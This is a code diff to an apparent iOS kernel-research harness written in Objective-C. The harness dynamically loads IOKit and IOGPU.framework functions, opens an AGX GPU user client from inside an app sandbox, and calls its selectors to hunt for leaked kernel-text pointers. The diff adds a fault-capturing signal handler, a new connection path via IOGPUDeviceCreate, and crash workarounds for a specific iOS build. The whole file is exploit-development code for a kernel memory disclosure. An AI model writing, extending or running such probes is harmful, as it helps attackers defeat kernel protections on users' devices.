@@ -33,8 +33,10 @@
 #import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
+#import <execinfo.h>
+#import <signal.h>
 
-#define P207_BUILD @"p207-uc-output-residue-v1"
+#define P207_BUILD @"p207-uc-output-residue-v2-no-matching-cfrelease"
 
 typedef int (*fn_IOServiceOpen)(uint32_t service, mach_port_t task, uint32_t type, uint32_t *conn);
 typedef int (*fn_IOServiceClose)(uint32_t conn);
@@ -52,6 +54,34 @@ static fn_IOServiceGetMatchingService p_IOServiceGetMatchingService;
 static fn_IOConnectCallStructMethod p_IOConnectCallStructMethod;
 
 static int g_p207_lfd = -1;
+static void p207_crash_handler(int sig, siginfo_t *info, void *uc) {
+    (void)uc;
+    if (g_p207_lfd >= 0) {
+        char buf[256];
+        int n = snprintf(buf, sizeof buf, "\n!!! P207 FAULT CAPTURED: sig=%d code=%d si_addr=%p -> log flushed, exiting cleanly\n", sig, info ? info->si_code : 0, info ? info->si_addr : NULL);
+        if (n > 0) write(g_p207_lfd, buf, (size_t)(n < (int)sizeof buf ? n : (int)sizeof buf));
+        void *bt[32];
+        int cnt = backtrace(bt, 32);
+        const char *hdr = "--- backtrace PCs ---\n";
+        write(g_p207_lfd, hdr, strlen(hdr));
+        for (int i = 0; i < cnt; i++) {
+            char l[64]; int m = snprintf(l, sizeof l, "  [%02d] %p\n", i, bt[i]);
+            if (m > 0) write(g_p207_lfd, l, (size_t)(m < 64 ? m : 63));
+        }
+        fsync(g_p207_lfd);
+    }
+    _exit(128 + sig);
+}
+static void p207_install_crash_guard(void) {
+    int sigs[] = { SIGSEGV, SIGBUS, SIGILL, SIGABRT, SIGTRAP, SIGFPE };
+    for (int i = 0; i < 6; i++) {
+        struct sigaction sa; memset(&sa, 0, sizeof sa);
+        sa.sa_sigaction = p207_crash_handler;
+        sa.sa_flags = SA_SIGINFO | SA_RESETHAND;
+        sigemptyset(&sa.sa_mask);
+        sigaction(sigs[i], &sa, NULL);
+    }
+}
 static void p207_log(NSString *s) {
     if (!s) return;
     const char *c = s.UTF8String;
@@ -91,6 +121,7 @@ static void analyze_output(NSString *label, const uint8_t *b, size_t n, int unwr
     NSString *lp = [docs stringByAppendingPathComponent:@"p207_residue_log.txt"];
     int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_TRUNC | O_WRONLY, 0644);
     g_p207_lfd = lfd;
+    p207_install_crash_guard();
     BOOL killSw = [[NSFileManager defaultManager] fileExistsAtPath:[docs stringByAppendingPathComponent:@"p207_noarm.txt"]];
 
     p207_log([NSString stringWithFormat:@"=== p207 session %@ BUILD %@ ===", LabLocalMilitaryNow() ?: @"?", P207_BUILD]);
@@ -106,32 +137,56 @@ static void analyze_output(NSString *label, const uint8_t *b, size_t n, int unwr
     p_IOServiceMatching = (fn_IOServiceMatching)dlsym(h, "IOServiceMatching");
     p_IOServiceGetMatchingService = (fn_IOServiceGetMatchingService)dlsym(h, "IOServiceGetMatchingService");
     p_IOConnectCallStructMethod = (fn_IOConnectCallStructMethod)dlsym(h, "IOConnectCallStructMethod");
-    mach_port_t mainPort = 0;
-    mach_port_t *pmp = (mach_port_t *)dlsym(h, "kIOMainPortDefault");
-    if (!pmp) pmp = (mach_port_t *)dlsym(h, "kIOMasterPortDefault");
-    if (pmp) mainPort = *pmp;
-
     if (!p_IOServiceOpen || !p_IOConnectCallStructMethod || !p_IOServiceMatching) {
         p207_log(@"STOP missing IOKit symbols"); if (lfd >= 0) close(lfd); return @"p207: missing symbols";
     }
 
-    /* Find an openable GPU user client (type 1) — try AGX service names, then IOGPU. */
-    const char *svcNames[] = { "AGXAcceleratorG18P", "AGXAccelerator", "IOGPU" };
-    uint32_t conn = 0, service = 0; const char *usedName = NULL;
-    for (int i = 0; i < 3 && !conn; i++) {
-        CFMutableDictionaryRef m = p_IOServiceMatching(svcNames[i]);
-        uint32_t svc = m && p_IOServiceGetMatchingService ? p_IOServiceGetMatchingService(mainPort, m) : 0;
-        if (m) CFRelease(m);
-        if (!svc) { p207_log([NSString stringWithFormat:@"[open] service %s: not found", svcNames[i]]); continue; }
-        uint32_t c = 0; int kr = p_IOServiceOpen(svc, mach_task_self(), 1, &c);
-        p207_log([NSString stringWithFormat:@"[open] service %s type=1 -> kr=0x%x conn=0x%x", svcNames[i], (unsigned)kr, (unsigned)c]);
-        p_IOObjectRelease(svc);
-        if (kr == 0 && c) { conn = c; usedName = svcNames[i]; }
+    /* PRIMARY: IOGPUDeviceCreate + IOGPUDeviceGetConnect (P191's proven IOGPU.framework path). */
+    uint32_t conn = 0; const char *usedName = NULL;
+    p207_log(@"[step A1] dlopen IOGPU.framework ...");
+    void *ig = dlopen("/System/Library/Frameworks/IOGPU.framework/IOGPU", RTLD_NOW);
+    p207_log([NSString stringWithFormat:@"[step A2] IOGPU.framework handle=%p", ig]);
+    if (ig) {
+        void *(*devCreate)(void *) = (void *(*)(void *))dlsym(ig, "IOGPUDeviceCreate");
+        mach_port_t (*devConn)(void *) = (mach_port_t (*)(void *))dlsym(ig, "IOGPUDeviceGetConnect");
+        p207_log([NSString stringWithFormat:@"[step A3] dlsym devCreate=%p devConn=%p", devCreate, devConn]);
+        if (devCreate && devConn) {
+            p207_log(@"[step A4] calling IOGPUDeviceCreate(NULL)...");
+            void *dev = devCreate(NULL);
+            p207_log([NSString stringWithFormat:@"[step A5] IOGPUDeviceCreate returned %p", dev]);
+            if (dev) {
+                p207_log(@"[step A6] calling IOGPUDeviceGetConnect(dev)...");
+                mach_port_t c = devConn(dev);
+                p207_log([NSString stringWithFormat:@"[step A7] IOGPUDeviceGetConnect -> 0x%x", (unsigned)c]);
+                if (c) { conn = (uint32_t)c; usedName = "IOGPUDeviceGetConnect"; }
+            }
+        }
     }
+
+    /* FALLBACK: raw IOServiceOpen with fine-grained step logs. mainPort = 0 (never dereference kIOMainPortDefault symbol blindly). */
+    mach_port_t mainPort = 0;
     if (!conn) {
-        p207_log(@"[open] NO type-1 GPU user client openable from this sandbox — lane closed from this app context. hasKread=NO.");
-        if (lfd >= 0) close(lfd);
-        return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil];
+        p207_log(@"[step B1] IOGPUDeviceGetConnect path unavailable — entering raw IOServiceOpen fallback");
+        const char *svcNames[] = { "AGXAcceleratorG18P", "AGXAccelerator", "IOGPU" };
+        for (int i = 0; i < 3 && !conn; i++) {
+            p207_log([NSString stringWithFormat:@"[step B3.%d] before IOServiceMatching('%s')", i, svcNames[i]]);
+            CFMutableDictionaryRef m = p_IOServiceMatching(svcNames[i]);
+            p207_log([NSString stringWithFormat:@"[step B4.%d] IOServiceMatching -> %p", i, m]);
+            uint32_t svc = 0;
+            if (m && p_IOServiceGetMatchingService) {
+                p207_log([NSString stringWithFormat:@"[step B5.%d] before IOServiceGetMatchingService(mainPort=0)...", i]);
+                svc = p_IOServiceGetMatchingService(mainPort, m);
+                p207_log([NSString stringWithFormat:@"[step B6.%d] IOServiceGetMatchingService -> svc=0x%x", i, (unsigned)svc]);
+            }
+            /* Do NOT CFRelease IOServiceMatching result: proven EXC_BREAKPOINT at CFRelease+84 on iOS 27 (24C65 .ips 23:57:21). */
+            if (!svc) continue;
+            uint32_t c = 0;
+            p207_log([NSString stringWithFormat:@"[step B7.%d] before IOServiceOpen(svc=0x%x, task, type=1)...", i, (unsigned)svc]);
+            int kr = p_IOServiceOpen(svc, mach_task_self(), 1, &c);
+            p207_log([NSString stringWithFormat:@"[step B8.%d] IOServiceOpen returned kr=0x%x conn=0x%x", i, (unsigned)kr, (unsigned)c]);
+            p_IOObjectRelease(svc);
+            if (kr == 0 && c) { conn = c; usedName = svcNames[i]; }
+        }
     }
     p207_log([NSString stringWithFormat:@"[open] CONNECTED via %s conn=0x%x — running benign fixed-size AGX selectors (exact table count0/count1).", usedName ?: "?", (unsigned)conn]);
 
@@ -228,7 +283,7 @@ static void analyze_output(NSString *label, const uint8_t *b, size_t n, int unwr
         free(in); free(out);
     }
 
-    if (p_IOServiceClose && conn) p_IOServiceClose(conn);
+    if (p_IOServiceClose && conn && usedName && strcmp(usedName, "IOGPUDeviceGetConnect") != 0) p_IOServiceClose(conn);
 
     /* 24C65 on-device vote from any leaked kernel-text qwords (also 23F77/23H30 tables supported). */
     NSString *osv = [LabDeviceProfile osversion] ?: @"";
